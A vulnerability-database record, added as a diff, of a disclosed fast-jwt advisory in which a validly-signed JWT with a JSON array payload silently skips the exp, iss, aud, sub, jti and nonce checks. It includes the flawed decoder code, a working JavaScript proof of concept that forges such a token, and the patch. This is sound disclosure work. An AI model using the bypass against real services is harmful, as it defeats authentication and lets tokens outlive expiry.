@@ -1,0 +1,230 @@
+advisory_id: GHSA-5hjw-83fp-phq9
+datasource_id: github_osv/GHSA-5hjw-83fp-phq9
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-5hjw-83fp-phq9/GHSA-5hjw-83fp-phq9.json
+aliases:
+  - CVE-2026-107723
+summary: |
+  fast-jwt : Silent claim-validator bypass when JWT payload is a JSON array
+  ### Summary
+   `fast-jwt`'s `createVerifier` silently skips **all** configured claim validators (`exp`, `nbf`, `iss`, `aud`, `sub`, `jti`, `nonce`) when a validly-signed JWT carries a JSON array as its payload instead of an object. The verifier reports success while having enforced only the signature. This breaks the library's documented `allowedIss` / `allowedAud` / `allowedSub` / expiry / replay-protection guarantees and violates RFC 7519 §7.2 step 10, which requires the JWT Claims Set to be a JSON object.
+
+  ### Details
+  The decoder validates the **header** is a non-array object but the **payload** check is missing the `Array.isArray` guard:
+
+    ```javascript
+    // src/decoder.js:49 — header check (correct)
+    if (!header || typeof header !== 'object' || Array.isArray(header)) {
+      throw new TokenError(TokenError.codes.malformed, 'The token header is not a valid JSON object.')
+    }
+
+    // src/decoder.js:65 — payload check (vulnerable)
+    if (!payload || typeof payload !== 'object') {     // typeof [] === 'object'
+      throw new TokenError(TokenError.codes.invalidPayload, 'The payload must be an object', { payload })
+    }
+
+    Because typeof [] === 'object' in JavaScript, an array payload passes the decoder.
+
+    In the verifier's validator loop, every check is short-circuited by an in-test that is always false for an array (arrays have only
+    numeric indices and length):
+
+    // src/verifier.js:304-323
+    for (const { type, claim, allowed, array, modifier, greater, errorCode, errorVerb } of validators) {
+      const value = payload[claim]
+      ...
+      if (!(claim in payload)) {     // 'exp' in [] === false, 'iss' in [] === false, etc.
+        continue                      // every validator silently skipped
+      }
+      ...
+    }
+
+    Result: exp, nbf, iss (allowedIss), aud (allowedAud), sub (allowedSub), jti, and nonce checks are all skipped without any error
+    returned to the caller. The verifier returns the array as the payload.
+
+    requiredClaims, which uses the same in-test but throws instead of continue (verifier.js:295), does block the bypass — but it is
+    opt-in and not commonly configured.
+
+    GHSA-gm45-q3v2-6cf8 (CVE-2025-30144) previously patched the case where an individual claim value is an array. That fix operates
+    inside the validator loop body and is never reached for this variant.
+  ```
+
+  ### PoC
+
+    ```javascript
+  const { createVerifier } = require('fast-jwt')
+    const crypto = require('crypto')
+
+    const key = 'shared-secret'
+    const header = Buffer.from(JSON.stringify({ alg: 'HS256', typ: 'JWT' })).toString('base64url')
+    const payload = Buffer.from(JSON.stringify(['attacker', 'role:admin'])).toString('base64url')
+    const sig = crypto.createHmac('sha256', key).update(`${header}.${payload}`).digest('base64url')
+    const token = `${header}.${payload}.${sig}`
+
+    const verify = createVerifier({
+      key,
+      allowedIss: ['legit-issuer'],
+      allowedAud: ['legit-audience'],
+      allowedSub: ['legit-subject']
+      // exp enforcement is on by default
+    })
+
+    console.log(verify(token))
+    // Output: [ 'attacker', 'role:admin' ]
+    // No error thrown. allowedIss/allowedAud/allowedSub/exp all skipped.
+
+    // Control: an object payload with the same garbage claims is correctly rejected:
+    const bad = Buffer.from(JSON.stringify({ iss: 'attacker', exp: 1 })).toString('base64url')
+    const sig2 = crypto.createHmac('sha256', key).update(`${header}.${bad}`).digest('base64url')
+    verify(`${header}.${bad}.${sig2}`)
+    // Throws: "The token has expired at 1970-01-01T00:00:01.000Z."
+
+    Verified against fast-jwt v6.2.4 (current master, commit a510448).
+
+  ```
+
+    Suggested patch (src/decoder.js:65):
+
+    - if (!payload || typeof payload !== 'object') {
+    + if (!payload || typeof payload !== 'object' || Array.isArray(payload)) {
+        throw new TokenError(TokenError.codes.invalidPayload, 'The payload must be an object', { payload })
+      }
+
+    This mirrors the existing header guard at line 49.
+
+  ### Impact
+  Type: Silent authorization-validator bypass. When a validly-signed JWT carries a JSON array as its payload, createVerifier skips every configured claim validator (exp, nbf, iss/allowedIss, aud/allowedAud, sub/allowedSub, jti, nonce) and returns success. Only the signature is actually checked; the verifier gives no error or warning that the configured defenses did not run.
+
+  Who is impacted: Any application using fast-jwt's createVerifier with claim-validation options and where an attacker can produce or
+     influence a validly-signed token. The realistic deployments are:
+
+    - Shared-HMAC microservice meshes — any party holding the secret can mint a token accepted by every other verifier with audience, issuer, and expiry enforcement disabled.
+    - Multi-tenant token issuers and SSO backends — a tenant or upstream caller able to influence payload shape can obtain
+    forever-tokens accepted platform-wide.
+    - Delegated signing / weak issuer-side input validation — any issuer that serializes attacker-controlled JSON into the payload
+    without enforcing object shape.
+
+    Consequences: forever-tokens (expiry bypass), cross-service replay (audience bypass), issuer spoofing in federated/OIDC setups,
+    revocation-list bypass via missing jti, OIDC nonce replay, and audit-trail corruption (payload.sub is undefined so authenticated
+    requests appear unattributable in logs).
+impacted_packages:
+  - purl: pkg:npm/fast-jwt
+    affected_versions: vers:npm/<=6.2.4
+    fixed_versions: vers:npm/6.3.0
+    affected_packages:
+      - pkg:npm/fast-jwt@0.1.0
+      - pkg:npm/fast-jwt@0.1.1
+      - pkg:npm/fast-jwt@0.2.0
+      - pkg:npm/fast-jwt@0.3.0
+      - pkg:npm/fast-jwt@0.3.1
+      - pkg:npm/fast-jwt@0.4.0
+      - pkg:npm/fast-jwt@0.4.1
+      - pkg:npm/fast-jwt@0.4.2
+      - pkg:npm/fast-jwt@0.5.0
+      - pkg:npm/fast-jwt@0.5.1
+      - pkg:npm/fast-jwt@1.0.0
+      - pkg:npm/fast-jwt@1.1.0
+      - pkg:npm/fast-jwt@1.1.1
+      - pkg:npm/fast-jwt@1.1.2
+      - pkg:npm/fast-jwt@1.1.3
+      - pkg:npm/fast-jwt@1.2.0
+      - pkg:npm/fast-jwt@1.3.0
+      - pkg:npm/fast-jwt@1.3.1
+      - pkg:npm/fast-jwt@1.3.2
+      - pkg:npm/fast-jwt@1.4.0
+      - pkg:npm/fast-jwt@1.4.1
+      - pkg:npm/fast-jwt@1.5.0
+      - pkg:npm/fast-jwt@1.5.1
+      - pkg:npm/fast-jwt@1.5.2
+      - pkg:npm/fast-jwt@1.5.3
+      - pkg:npm/fast-jwt@1.5.4
+      - pkg:npm/fast-jwt@1.6.0
+      - pkg:npm/fast-jwt@1.6.1
+      - pkg:npm/fast-jwt@1.7.0
+      - pkg:npm/fast-jwt@1.7.1
+      - pkg:npm/fast-jwt@1.7.2
+      - pkg:npm/fast-jwt@2.0.0
+      - pkg:npm/fast-jwt@2.0.2
+      - pkg:npm/fast-jwt@2.1.0
+      - pkg:npm/fast-jwt@2.2.0
+      - pkg:npm/fast-jwt@2.2.1
+      - pkg:npm/fast-jwt@2.2.2
+      - pkg:npm/fast-jwt@2.2.3
+      - pkg:npm/fast-jwt@3.0.0
+      - pkg:npm/fast-jwt@3.1.0
+      - pkg:npm/fast-jwt@3.1.1
+      - pkg:npm/fast-jwt@3.2.0
+      - pkg:npm/fast-jwt@3.3.0
+      - pkg:npm/fast-jwt@3.3.1
+      - pkg:npm/fast-jwt@3.3.2
+      - pkg:npm/fast-jwt@3.3.3
+      - pkg:npm/fast-jwt@4.0.0
+      - pkg:npm/fast-jwt@4.0.1
+      - pkg:npm/fast-jwt@4.0.2
+      - pkg:npm/fast-jwt@4.0.3
+      - pkg:npm/fast-jwt@4.0.5
+      - pkg:npm/fast-jwt@4.0.6
+      - pkg:npm/fast-jwt@5.0.0
+      - pkg:npm/fast-jwt@5.0.1
+      - pkg:npm/fast-jwt@5.0.2
+      - pkg:npm/fast-jwt@5.0.5
+      - pkg:npm/fast-jwt@5.0.6
+      - pkg:npm/fast-jwt@6.0.0
+      - pkg:npm/fast-jwt@6.0.1
+      - pkg:npm/fast-jwt@6.0.2
+      - pkg:npm/fast-jwt@6.1.0
+      - pkg:npm/fast-jwt@6.2.0
+      - pkg:npm/fast-jwt@6.2.1
+      - pkg:npm/fast-jwt@6.2.2
+      - pkg:npm/fast-jwt@6.2.3
+      - pkg:npm/fast-jwt@6.2.4
+    fixed_packages:
+      - pkg:npm/fast-jwt@6.3.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/nearform/fast-jwt
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/nearform/fast-jwt
+        commit: 86e83efd8b5244f50859532d99244f0a9a9a4368
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-5hjw-83fp-phq9/GHSA-5hjw-83fp-phq9.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-1287
+references:
+  - url: https://github.com/nearform/fast-jwt
+    reference_type:
+    reference_id:
+  - url: https://github.com/nearform/fast-jwt/commit/86e83efd8b5244f50859532d99244f0a9a9a4368
+    reference_type:
+    reference_id:
+  - url: https://github.com/nearform/fast-jwt/pull/639
+    reference_type:
+    reference_id:
+  - url: https://github.com/nearform/fast-jwt/security/advisories/GHSA-5hjw-83fp-phq9
+    reference_type:
+    reference_id:
+  - url: https://github.com/nearform/fast-jwt/releases/tag/v6.3.0
+    reference_type: other
+    reference_id: v6.3.0
+exploits: []
+status: Published
+date_published: '2026-10-08 22:01:58+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.3'
+  risk_score: '3.6'
